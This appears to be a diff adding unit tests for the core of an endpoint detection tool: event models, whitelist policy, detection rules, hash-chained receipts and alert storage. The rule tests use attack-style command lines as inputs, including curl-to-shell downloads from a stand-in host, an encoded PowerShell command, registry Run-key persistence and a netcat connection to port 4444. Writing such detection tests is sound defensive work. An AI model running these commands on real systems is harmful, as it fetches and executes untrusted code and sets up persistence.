@@ -1,0 +1,302 @@
+﻿# -*- coding: utf-8 -*-
+"""core/ 跨平台内核的单元测试（标准库 unittest）。
+
+对应 docs/platforms/parity.md 中的「PowerShell 测试 → Python 测试」对照表。
+运行：python -m unittest discover -s tests -p "test_*.py"
+"""
+import json
+import os
+import shutil
+import sys
+import tempfile
+import unittest
+
+ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+if ROOT not in sys.path:
+    sys.path.insert(0, ROOT)
+
+from core import models, policy, receipts, rules, store
+
+
+# ---------------------------------------------------------------- models
+class TestModels(unittest.TestCase):
+    def test_event_roundtrip(self):
+        ev = models.Event(
+            event_type=models.EVENT_PROCESS_CREATE, host='h1', os='linux',
+            process=models.Process(name='bash', path='/bin/bash', pid=1, ppid=0,
+                                   command_line='bash -c id'),
+            parent=models.Process(name='sshd', path='/usr/sbin/sshd'),
+            target={'path': '/tmp/a'},
+        )
+        again = models.Event.from_dict(ev.to_dict())
+        self.assertEqual(again.process.name, 'bash')
+        self.assertEqual(again.parent_image, '/usr/sbin/sshd')
+        self.assertEqual(again.target['path'], '/tmp/a')
+
+    def test_event_from_json(self):
+        line = json.dumps({'event_type': 'process_create', 'process': {'name': 'x'}})
+        ev = models.Event.from_json(line)
+        self.assertEqual(ev.event_type, 'process_create')
+        self.assertEqual(ev.image, 'x')
+
+    def test_alert_json_has_schema_and_compact(self):
+        a = models.Alert(rule='R2', rule_name='编码命令行', level='high')
+        s = a.to_json()
+        self.assertIn('"schema":"aegis-alert/v1"', s)
+        self.assertNotIn(' ', s)
+
+    def test_alert_roundtrip_ignores_unknown_fields(self):
+        a = models.Alert(rule='R1', rule_name='x')
+        d = a.to_dict()
+        d['future_field'] = 'ignored'
+        b = models.Alert.from_dict(d)
+        self.assertEqual(b.rule, 'R1')
+
+    def test_tolerance_counts_entries(self):
+        data = {
+            'version': 1,
+            'categories': {
+                'a': {'processNames': ['x', 'y'], 'hardPaths': ['C:/p'], 'pathPrefixes': [], 'cmdlinePatterns': []},
+                'b': {'processNames': [], 'hardPaths': [], 'pathPrefixes': ['D:/w/'], 'cmdlinePatterns': ['*ops*']},
+            },
+            'forbiddenTargets': ['lsass'],
+        }
+        tol = models.Tolerance(data)
+        self.assertEqual(tol.count, 6)  # 2 names + 1 hard + 1 prefix + 1 cmdline + 1 forbidden
+        self.assertEqual(tol.process_names, ['x', 'y'])
+
+
+# ---------------------------------------------------------------- policy
+class TestPolicy(unittest.TestCase):
+    def setUp(self):
+        self.tol = models.Tolerance({
+            'version': 2,
+            'categories': {
+                'base': {
+                    'processNames': ['explorer', 'Code'],
+                    'hardPaths': ['C:\\Windows\\explorer.exe'],
+                    'pathPrefixes': ['D:\\Work\\'],
+                    'cmdlinePatterns': ['*C:\\Ops\\*'],
+                }
+            },
+            'forbiddenTargets': ['lsass'],
+        })
+
+    def test_load_missing_file_returns_empty(self):
+        tol = policy.load_tolerance(os.path.join(tempfile.gettempdir(), '__no_such_tol__.json'))
+        self.assertEqual(tol.count, 0)
+        self.assertEqual(tol.source, 'default(empty)')
+
+    def test_load_real_tolerance_has_many_rules(self):
+        # 仓库里的真实清单（如存在）
+        path = os.path.join(ROOT, 'computer', 'immune-tolerance.json')
+        if not os.path.isfile(path):
+            self.skipTest('真实清单不存在')
+        tol = policy.load_tolerance(path)
+        self.assertGreaterEqual(tol.count, 80)
+
+    def test_process_name_case_insensitive(self):
+        self.assertTrue(policy.is_tolerated(self.tol, process_name='EXPLORER'))
+        self.assertFalse(policy.is_tolerated(self.tol, process_name='not-whitelisted'))
+
+    def test_hard_path_exact_match_only(self):
+        self.assertTrue(policy.is_tolerated(self.tol, path='c:\\windows\\EXPLORER.EXE'))
+        self.assertFalse(policy.is_tolerated(self.tol, path='C:\\Windows\\explorer2.exe'))
+
+    def test_path_prefix_boundary(self):
+        self.assertTrue(policy.is_tolerated(self.tol, path='D:\\Work\\a\\b.exe'))
+        self.assertFalse(policy.is_tolerated(self.tol, path='D:\\Workshop\\b.exe'))
+
+    def test_cmdline_glob(self):
+        self.assertTrue(policy.is_tolerated(self.tol, command_line='powershell -File C:\\Ops\\x.ps1'))
+        self.assertFalse(policy.is_tolerated(self.tol, command_line='powershell -File C:\\Evil\\x.ps1'))
+
+    def test_forbidden_by_name(self):
+        self.assertTrue(policy.is_forbidden(self.tol, process_name='LSASS'))
+        self.assertFalse(policy.is_forbidden(self.tol, process_name='notepad'))
+
+    def test_forbidden_system_critical_paths(self):
+        for stem in ('lsass', 'csrss', 'winlogon', 'wininit', 'services'):
+            self.assertTrue(policy.is_forbidden(self.tol, path='C:\\Windows\\System32\\%s.exe' % stem),
+                            stem)
+        self.assertFalse(policy.is_forbidden(self.tol, path='C:\\Windows\\System32\\notepad.exe'))
+
+    def test_forbidden_is_independent_of_tolerance(self):
+        # 禁区判定独立于白名单：lsass 不在白名单，但仍属禁区；调用方必须先查禁区再谈白名单
+        self.assertFalse(policy.is_tolerated(self.tol, process_name='lsass'))
+        self.assertTrue(policy.is_forbidden(self.tol, process_name='lsass'))
+
+
+# ---------------------------------------------------------------- rules
+def _proc_ev(image, cmd='', parent='', etype=models.EVENT_PROCESS_CREATE, **kw):
+    return models.Event(
+        event_type=etype, host='h', os='linux',
+        process=models.Process(name=os.path.basename(image), path=image, command_line=cmd),
+        parent=models.Process(name=os.path.basename(parent), path=parent),
+        target=kw.get('target', {}),
+    )
+
+
+class TestRules(unittest.TestCase):
+    def rules_hit(self, ev):
+        return [a.rule for a in rules.evaluate(ev)]
+
+    def test_r1_office_spawns_shell(self):
+        ev = _proc_ev('/usr/bin/bash', parent='C:\\Program Files\\Microsoft Office\\winword.exe')
+        self.assertIn('R1', self.rules_hit(ev))
+
+    def test_r1_not_triggered_for_normal_parent(self):
+        ev = _proc_ev('/usr/bin/bash', parent='/usr/sbin/sshd')
+        self.assertNotIn('R1', self.rules_hit(ev))
+
+    def test_r2_encoded_command(self):
+        ev = _proc_ev('/usr/bin/pwsh', cmd='pwsh -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQ==')
+        # base64 长度不足 20 的样例也应触发 frombase64 变体
+        ev2 = _proc_ev('/usr/bin/pwsh', cmd='powershell -EncodedCommand ' + 'A' * 40)
+        self.assertIn('R2', self.rules_hit(ev2))
+
+    def test_r2_not_triggered_for_plain_command(self):
+        ev = _proc_ev('/bin/ls', cmd='ls -la /tmp')
+        self.assertNotIn('R2', self.rules_hit(ev))
+
+    def test_r3_download_exec(self):
+        ev = _proc_ev('/bin/bash', cmd='curl -s http://evil.example/x.sh | sh')
+        self.assertIn('R3', self.rules_hit(ev))
+
+    def test_r3_not_triggered_without_url(self):
+        ev = _proc_ev('/bin/bash', cmd='curl --version')
+        self.assertNotIn('R3', self.rules_hit(ev))
+
+    def test_r16_registry_run_key(self):
+        ev = models.Event(event_type=models.EVENT_REGISTRY_WRITE,
+                          process=models.Process(name='reg', path='C:\\Windows\\reg.exe'),
+                          target={'path': 'HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\evil'})
+        self.assertIn('R16', self.rules_hit(ev))
+
+    def test_r16_winlogon_shell(self):
+        ev = models.Event(event_type=models.EVENT_REGISTRY_WRITE,
+                          target={'key': 'HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Shell'})
+        self.assertIn('R16', self.rules_hit(ev))
+
+    def test_r16_plain_registry_write_no_alert(self):
+        ev = models.Event(event_type=models.EVENT_REGISTRY_WRITE,
+                          target={'path': 'HKLM\\SOFTWARE\\Vendor\\Config\\Value'})
+        self.assertNotIn('R16', self.rules_hit(ev))
+
+    def test_r6_suspicious_port(self):
+        ev = models.Event(event_type=models.EVENT_NETWORK_CONNECT,
+                          process=models.Process(name='nc', path='/usr/bin/nc'),
+                          target={'host': '1.2.3.4', 'port': 4444})
+        self.assertIn('R6', self.rules_hit(ev))
+
+    def test_r6_common_port_no_alert(self):
+        ev = models.Event(event_type=models.EVENT_NETWORK_CONNECT,
+                          target={'host': '1.2.3.4', 'port': 443})
+        self.assertNotIn('R6', self.rules_hit(ev))
+
+    def test_alert_fields_populated(self):
+        ev = _proc_ev('/bin/bash', cmd='wget http://x/y -O /tmp/y', parent='/usr/sbin/sshd')
+        alerts = rules.evaluate(ev)
+        self.assertTrue(alerts)
+        a = alerts[0]
+        self.assertEqual(a.os, 'linux')
+        self.assertTrue(a.rule.startswith('R'))
+        self.assertTrue(a.technique)
+
+    def test_evaluate_all_aggregates(self):
+        evs = [
+            _proc_ev('/bin/bash', cmd='curl http://x/y | sh'),
+            models.Event(event_type=models.EVENT_NETWORK_CONNECT, target={'port': 1337}),
+        ]
+        self.assertEqual(len(rules.evaluate_all(evs)), 2)
+
+
+# ---------------------------------------------------------------- receipts
+class TestReceipts(unittest.TestCase):
+    def test_canonical_sorted(self):
+        self.assertEqual(receipts.canonical_json({'b': 1, 'a': 2}), '{"a":2,"b":1}')
+
+    def test_canonical_nested(self):
+        self.assertEqual(receipts.canonical_json({'z': {'b': 1, 'a': 2}}), '{"z":{"a":2,"b":1}}')
+
+    def test_canonical_list_and_unicode(self):
+        out = receipts.canonical_json({'x': ['中', 1, True, None]})
+        self.assertIn('"中"', out)
+
+    def test_hash_stable_and_format(self):
+        r = {'receipt_id': 'cap-1', 'decision': 'Confirm'}
+        h1, h2 = receipts.receipt_hash(r), receipts.receipt_hash(r)
+        self.assertEqual(h1, h2)
+        self.assertRegex(h1, r'^sha256:[a-f0-9]{64}$')
+
+    def test_hash_sensitive(self):
+        a = receipts.receipt_hash({'receipt_id': 'cap-1', 'decision': 'Confirm'})
+        b = receipts.receipt_hash({'receipt_id': 'cap-1', 'decision': 'Deny'})
+        self.assertNotEqual(a, b)
+
+    def test_zero_chain_head(self):
+        self.assertEqual(receipts.last_hash([]), receipts.ZERO_HASH)
+
+    def test_append_and_verify_chain(self):
+        lines = []
+        for i in range(3):
+            lines.append(receipts.append_receipt(lines, {'receipt_id': 'cap-%d' % i, 'decision': 'Allow'}))
+        res = receipts.verify_chain(lines)
+        self.assertTrue(res['ok'], res)
+        self.assertEqual(res['total'], 3)
+
+    def test_tamper_detected(self):
+        lines = [receipts.append_receipt([], {'receipt_id': 'cap-1', 'decision': 'Deny'})]
+        obj = json.loads(lines[0])
+        obj['decision'] = 'Allow'
+        res = receipts.verify_chain([json.dumps(obj, ensure_ascii=False)])
+        self.assertFalse(res['ok'])
+
+    def test_broken_chain_detected(self):
+        l1 = receipts.append_receipt([], {'receipt_id': 'a'})
+        l2 = receipts.append_receipt([l1], {'receipt_id': 'b'})
+        # 去掉第一条，链断裂
+        res = receipts.verify_chain([l2])
+        self.assertFalse(res['ok'])
+
+    def test_bad_json_counted_as_failure(self):
+        res = receipts.verify_chain(['not json'])
+        self.assertFalse(res['ok'])
+        self.assertEqual(res['total'], 1)
+
+
+# ---------------------------------------------------------------- store
+class TestStore(unittest.TestCase):
+    def setUp(self):
+        self.tmp = tempfile.mkdtemp(prefix='aegis-core-store-')
+
+    def tearDown(self):
+        shutil.rmtree(self.tmp, ignore_errors=True)
+
+    def test_read_events_skips_bad_lines(self):
+        p = os.path.join(self.tmp, 'ev.jsonl')
+        with open(p, 'w', encoding='utf-8') as f:
+            f.write(json.dumps({'event_type': 'process_create'}) + '\n')
+            f.write('BROKEN\n')
+            f.write(json.dumps({'event_type': 'network_connect'}) + '\n')
+        evs = list(store.read_events(p))
+        self.assertEqual(len(evs), 2)
+
+    def test_read_events_missing_file(self):
+        self.assertEqual(list(store.read_events(os.path.join(self.tmp, 'nope.jsonl'))), [])
+
+    def test_write_and_read_alerts_newest_first(self):
+        p = os.path.join(self.tmp, 'alerts.jsonl')
+        n = store.write_alerts(p, [models.Alert(rule='R%d' % i, rule_name='x') for i in range(3)])
+        self.assertEqual(n, 3)
+        alerts = store.read_alerts(p, limit=10)
+        self.assertEqual([a.rule for a in alerts], ['R2', 'R1', 'R0'])
+
+    def test_read_alerts_limit(self):
+        p = os.path.join(self.tmp, 'alerts2.jsonl')
+        store.write_alerts(p, [models.Alert(rule='R%d' % i, rule_name='x') for i in range(10)])
+        self.assertEqual(len(store.read_alerts(p, limit=3)), 3)
+
+
+if __name__ == '__main__':
+    unittest.main(verbosity=2)
